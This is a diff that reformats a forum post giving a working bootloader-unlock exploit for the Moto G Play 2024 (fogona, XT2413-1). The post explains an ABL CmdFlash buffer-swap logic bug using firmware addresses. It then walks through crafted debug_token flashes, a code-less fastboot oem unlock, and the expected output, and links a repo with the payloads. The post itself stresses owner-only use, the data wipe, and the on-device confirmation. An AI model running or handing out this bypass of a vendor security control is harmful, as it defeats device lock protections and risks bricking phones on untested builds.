@@ -1,118 +1,163 @@
-[B][SIZE=5]Moto G Play 2024 (fogona / XT2413-1) bootloader unlock — ABL CmdFlash buffer-swap method[/SIZE][/B]
+[b][size=5]Moto G Play 2024 (fogona / XT2413-1) bootloader unlock — ABL CmdFlash buffer-swap method[/size][/b]
 
-I unlocked the bootloader on my spare [B]Motorola Moto G Play 2024[/B] (fogona, XT2413-1) [B]without a Motorola unlock code[/B]. This uses a logic bug in ABL's CmdFlash fastboot handler combined with the debug_token engineering-state post-validator.
+I unlocked the bootloader on my spare [b]Motorola Moto G Play 2024[/b] (fogona, XT2413-1) [b]without a Motorola unlock code[/b]. This uses a logic bug in ABL's CmdFlash fastboot handler combined with the debug_token engineering-state post-validator.
 
-[B]Tested on:[/B] fogona XT2413-1, build U1TFS34.100-35-4-1, slot b, Cricket CID 0x0033, UFS storage.
+[b]Tested on:[/b] fogona XT2413-1, build U1TFS34.100-35-4-1, slot b, Cricket CID 0x0033, UFS storage.
 
-[B]Code, payloads, full write-up and redacted test log:[/B]
-[URL=https://github.com/maexah/moto-abl-bufswap-unlock]https://github.com/maexah/moto-abl-bufswap-unlock[/URL]
+[b]Code, payloads, full write-up and redacted test log:[/b]
+[url=https://github.com/maexah/moto-abl-bufswap-unlock]https://github.com/maexah/moto-abl-bufswap-unlock[/url]
 
-[QUOTE]
-[B]WARNING — READ BEFORE DOING ANYTHING[/B]
-[LIST]
-[*][B]This erases userdata and metadata[/B] when you confirm the unlock.
-[*][B]It permanently unlocks the bootloader[/B] (and may blow the unlock fuse if it is not already blown). There is no undo.
-[*][B]It is only tested on fogona build U1TFS34.100-35-4-1.[/B] Other builds/models may have different ABL code and could fail or brick.
+[quote]
+[b]WARNING — READ BEFORE DOING ANYTHING[/b]
+[list]
+[*][b]This erases userdata and metadata[/b] when you confirm the unlock.
+[*][b]It permanently unlocks the bootloader[/b] (and may blow the unlock fuse if it is not already blown). There is no undo.
+[*][b]It is only tested on fogona build U1TFS34.100-35-4-1.[/b] Other builds/models may have different ABL code and could fail or brick.
 [*]Use a device you own and can afford to lose. Back up first.
 [*]No Motorola firmware binaries are included in the repo.
-[/LIST]
-[/QUOTE]
+[/list]
+[/quote]
 
-[B][SIZE=4]How it works (short version)[/SIZE][/B]
+[b][size=4]How it works (short version)[/size][/b]
 
 ABL's CmdFlash handler (0x1f6c0 in this build) unconditionally swaps the two fastboot buffer pointers (0xeb200 <-> 0xeb208) when it starts, then processes the original data buffer. The raw fastboot dispatcher reloads [0xeb200] for its post-validators after the handler returns.
 
 flash:debug_token normally calls the signed debug-token verifier (0x1b810) and fails for non-package data. A two-step flash sequence abuses the swap instead:
 
-[LIST=1]
-[*][B]Phase A:[/B] flash a tiny non-package blob to debug_token -> expected [B]FAIL[/B]. CmdFlash swaps buffers, fails token validation, and the dispatcher clears the alternate buffer (B). The original non-package blob (A) is now at 0xeb208.
-[*][B]Phase B:[/B] flash a minimal valid SINGLE_N_LONELY package with an [B]empty <recipe>[/B] to debug_token -> expected [B]OKAY[/B]. CmdFlash swaps back (0xeb200 = A), parses the package without writing any partition/DeviceInfo data, and returns success. The debug_token post-validator (0x4a380) reloads [0xeb200], sees the non-package A buffer, matches debug_token, and calls 0x14af0(1) -> sets RAM state2 0x3579.
-[*][B]fastboot oem unlock with no code:[/B] state2 makes ABL skip the 20-byte unlock-code check and enter the normal unlock flow. You still get the on-screen confirmation, and confirming erases userdata/metadata and persists the unlocked state.
-[/LIST]
+[list=1]
+[*][b]Phase A:[/b] flash a tiny non-package blob to debug_token -> expected [b]FAIL[/b]. CmdFlash swaps buffers, fails token validation, and the dispatcher clears the alternate buffer (B). The original non-package blob (A) is now at 0xeb208.
+[*][b]Phase B:[/b] flash a minimal valid SINGLE_N_LONELY package with an [b]empty <recipe>[/b] to debug_token -> expected [b]OKAY[/b]. CmdFlash swaps back (0xeb200 = A), parses the package without writing any partition/DeviceInfo data, and returns success. The debug_token post-validator (0x4a380) reloads [0xeb200], sees the non-package A buffer, matches debug_token, and calls 0x14af0(1) -> sets RAM state2 0x3579.
+[*][b]fastboot oem unlock with no code:[/b] state2 makes ABL skip the 20-byte unlock-code check and enter the normal unlock flow. You still get the on-screen confirmation, and confirming erases userdata/metadata and persists the unlocked state.
+[/list]
 
-Phases A and B are [B]RAM-only[/B] and perform no partition or DeviceInfo writes. The persistent changes happen only when you confirm the unlock on the phone.
+Phases A and B are [b]RAM-only[/b] and perform no partition or DeviceInfo writes. The persistent changes happen only when you confirm the unlock on the phone.
 
 Full address-level analysis:
-[URL=https://github.com/maexah/moto-abl-bufswap-unlock/blob/main/docs/TECHNICAL-WRITEUP.md]docs/TECHNICAL-WRITEUP.md[/URL]
+[url=https://github.com/maexah/moto-abl-bufswap-unlock/blob/main/docs/TECHNICAL-WRITEUP.md]docs/TECHNICAL-WRITEUP.md[/url]
 
-[B][SIZE=4]Requirements[/SIZE][/B]
-[LIST]
+[b][size=4]Requirements[/size][/b]
+[list]
 [*]Linux/macOS host (or any environment with Python and fastboot)
 [*]Python 3.8+ (standard library only)
 [*]Android platform-tools (adb + fastboot)
 [*]USB cable, charged device
 [*]Moto G Play 2024 fogona on U1TFS34.100-35-4-1 (other builds not tested)
-[/LIST]
+[/list]
 
-[B][SIZE=4]Step-by-step[/SIZE][/B]
+[b][size=4]Step-by-step[/size][/b]
 
-[B]1. Clone and verify[/B]
-[CODE]git clone https://github.com/maexah/moto-abl-bufswap-unlock.git
+[b]1. Clone and verify[/b]
+
+[code]
+git clone https://github.com/maexah/moto-abl-bufswap-unlock.git
 cd moto-abl-bufswap-unlock
-
 python3 -m unittest discover -s tests -v
-python3 abl_bufswap.py build[/CODE]
+python3 abl_bufswap.py build
+[/code]
 
 Expected payload hashes:
-[CODE]e075f2f51cad23d0537186cfcd50f911ea954f9c2e32a437f45327f1b7899bbb  payloads/nonpkg_A.bin
-1dd72227508ca33b74a35bac40a0b8cf6d27dd25abb1bd53817930d6da85c9c3  payloads/pkg_empty_recipe.bin[/CODE]
 
-[B]2. Back up and boot to fastboot[/B]
+[code]
+e075f2f51cad23d0537186cfcd50f911ea954f9c2e32a437f45327f1b7899bbb  payloads/nonpkg_A.bin
+1dd72227508ca33b74a35bac40a0b8cf6d27dd25abb1bd53817930d6da85c9c3  payloads/pkg_empty_recipe.bin
+[/code]
+
+[b]2. Back up and boot to fastboot[/b]
 Back up anything important from Android first. Then either:
-[CODE]adb -s <SERIAL> reboot bootloader[/CODE]
+
+[code]
+adb -s <SERIAL> reboot bootloader
+[/code]
+
 or power off and boot to fastboot with the phone's key combo. Confirm:
-[CODE]fastboot devices[/CODE]
 
-[B]3. Check baseline state[/B]
-[CODE]python3 abl_bufswap.py check --serial <SERIAL>[/CODE]
+[code]
+fastboot devices
+[/code]
+
+[b]3. Check baseline state[/b]
+
+[code]
+python3 abl_bufswap.py check --serial <SERIAL>
+[/code]
+
 Expected:
-[CODE]securestate: oem_locked
-current-slot: b
-iswarrantyvoid: yes[/CODE]
 
-[B]4. Run Phase A + Phase B (RAM-only)[/B]
-[CODE]python3 abl_bufswap.py exploit --serial <SERIAL>[/CODE]
+[code]
+securestate: oem_locked
+current-slot: b
+iswarrantyvoid: yes
+[/code]
+
+[b]4. Run Phase A + Phase B (RAM-only)[/b]
+
+[code]
+python3 abl_bufswap.py exploit --serial <SERIAL>
+[/code]
+
 You should see output like:
-[CODE]Writing 'debug_token'         FAILED (remote: '')     # Phase A expected FAIL
+
+[code]
+Writing 'debug_token'         FAILED (remote: '')     # Phase A expected FAIL
 ...
 Writing 'debug_token'         (bootloader) Validating 'empty.recipe.xml'
                               (bootloader) Committing 'empty.recipe.xml'
-OKAY                                                  # Phase B expected OKAY[/CODE]
+OKAY                                                  # Phase B expected OKAY
+[/code]
 
-Do [B]not[/B] reboot between Phase A and Phase B. If Phase A returns OKAY instead of FAILED, stop and inspect; do not run unlock blindly.
+Do [b]not[/b] reboot between Phase A and Phase B. If Phase A returns OKAY instead of FAILED, stop and inspect; do not run unlock blindly.
 
-[B]5. Unlock (wipes data + on-device confirmation)[/B]
-[CODE]python3 abl_bufswap.py unlock --serial <SERIAL> --confirm-data-wipe[/CODE]
+[b]5. Unlock (wipes data + on-device confirmation)[/b]
+
+[code]
+python3 abl_bufswap.py unlock --serial <SERIAL> --confirm-data-wipe
+[/code]
+
 The command blocks while the phone shows the confirmation screen.
 
-[B]On the phone:[/B]
-[LIST=1]
-[*]Use [B]Volume keys[/B] to move the > marker to [B]UNLOCK THE BOOTLOADER[/B].
-[*]Press [B]Power[/B] to confirm.
+[b]On the phone:[/b]
+[list=1]
+[*]Use [b]Volume keys[/b] to move the > marker to [b]UNLOCK THE BOOTLOADER[/b].
+[*]Press [b]Power[/b] to confirm.
 [*]Do not choose DO NOT UNLOCK THE BOOTLOADER unless you want to abort.
-[/LIST]
+[/list]
 
 Expected bootloader output:
-[CODE](bootloader) Bootloader is unlocked!
-OKAY[/CODE]
 
-[B]6. Reboot and verify persistence[/B]
-[CODE]fastboot -s <SERIAL> reboot bootloader
+[code]
+(bootloader) Bootloader is unlocked!
+OKAY
+[/code]
+
+[b]6. Reboot and verify persistence[/b]
+
+[code]
+fastboot -s <SERIAL> reboot bootloader
 # wait for fastboot to reconnect, then:
-python3 abl_bufswap.py verify --serial <SERIAL>[/CODE]
+python3 abl_bufswap.py verify --serial <SERIAL>
+[/code]
+
 Expected:
-[CODE]securestate: flashing_unlocked
+
+[code]
+securestate: flashing_unlocked
 current-slot: b
 iswarrantyvoid: yes
-VERIFIED: securestate is flashing_unlocked (persistent unlock).[/CODE]
+VERIFIED: securestate is flashing_unlocked (persistent unlock).
+[/code]
 
 Then reboot to Android:
-[CODE]fastboot -s <SERIAL> reboot[/CODE]
+
+[code]
+fastboot -s <SERIAL> reboot
+[/code]
 
 Because userdata was erased, Android starts at the setup wizard. ADB is not available until you enable Developer Options + USB debugging after setup.
 
-[B][SIZE=4]Manual fastboot equivalent[/SIZE][/B]
-[CODE]fastboot -s <SERIAL> getvar securestate
+[b][size=4]Manual fastboot equivalent[/size][/b]
+
+[code]
+fastboot -s <SERIAL> getvar securestate
 fastboot -s <SERIAL> flash debug_token payloads/nonpkg_A.bin
 # expected FAILED
 fastboot -s <SERIAL> flash debug_token payloads/pkg_empty_recipe.bin
@@ -120,26 +165,30 @@ fastboot -s <SERIAL> flash debug_token payloads/pkg_empty_recipe.bin
 fastboot -s <SERIAL> oem unlock
 # select UNLOCK THE BOOTLOADER + Power
 fastboot -s <SERIAL> reboot bootloader
-fastboot -s <SERIAL> getvar securestate   # expect flashing_unlocked[/CODE]
+fastboot -s <SERIAL> getvar securestate   # expect flashing_unlocked
+[/code]
 
-[B][SIZE=4]Verified result on the test unit[/SIZE][/B]
-[CODE]baseline:  securestate: oem_locked
+[b][size=4]Verified result on the test unit[/size][/b]
+
+[code]
+baseline:  securestate: oem_locked
 Phase A:   FAILED (remote: '')
 Phase B:   OKAY  (Validating/Committing 'empty.recipe.xml')
 Phase C:   (bootloader) Bootloader is unlocked! / OKAY
-rebooted:  securestate: flashing_unlocked[/CODE]
+rebooted:  securestate: flashing_unlocked
+[/code]
 
 The phone rebooted into Android/MTP mode afterward. The full redacted transcript is in the repo under evidence/run-2026-12-18.log.
 
-[B][SIZE=4]FAQ / notes[/SIZE][/B]
-[LIST]
-[*][B]Warning: skip copying debug_token image avb footer (debug_token partition size: 0...)[/B] — normal. There is no GPT debug_token partition; ABL has a special-case name handler.
-[*][B]oem unlock prints usage: fastboot oem unlock < unlock code >[/B] — state2 was not set (e.g., Phase B failed or you rebooted between phases). Start again from Phase A without rebooting.
-[*][B]ADB missing after unlock[/B] — expected while Android is at fresh-setup with USB debugging off.
-[*][B]Will this work on other Moto devices/builds?[/B] Not automatically. The repo includes a porting checklist; verify the same ABL branch structure before testing. Do not blindly run on a daily driver.
-[*][B]Data safety:[/B] exploit only changes RAM; unlock is the permanent, destructive step. The CLI refuses unlock unless --confirm-data-wipe is supplied and never automates the on-screen button press.
-[/LIST]
+[b][size=4]FAQ / notes[/size][/b]
+[list]
+[*][b]Warning: skip copying debug_token image avb footer (debug_token partition size: 0...)[/b] — normal. There is no GPT debug_token partition; ABL has a special-case name handler.
+[*][b]oem unlock prints usage: fastboot oem unlock < unlock code >[/b] — state2 was not set (e.g., Phase B failed or you rebooted between phases). Start again from Phase A without rebooting.
+[*][b]ADB missing after unlock[/b] — expected while Android is at fresh-setup with USB debugging off.
+[*][b]Will this work on other Moto devices/builds?[/b] Not automatically. The repo includes a porting checklist; verify the same ABL branch structure before testing. Do not blindly run on a daily driver.
+[*][b]Data safety:[/b] exploit only changes RAM; unlock is the permanent, destructive step. The CLI refuses unlock unless --confirm-data-wipe is supplied and never automates the on-screen button press.
+[/list]
 
-[B][SIZE=4]Credits / license[/SIZE][/B]
-Research, tooling, and write-up: [B]Alexah Woods (maexah)[/B].
+[b][size=4]Credits / license[/size][/b]
+Research, tooling, and write-up: [b]Alexah Woods (maexah)[/b].
 Released under the MIT License. This is an independent research project, not affiliated with Motorola or Lenovo. Use responsibly and only on devices you own.
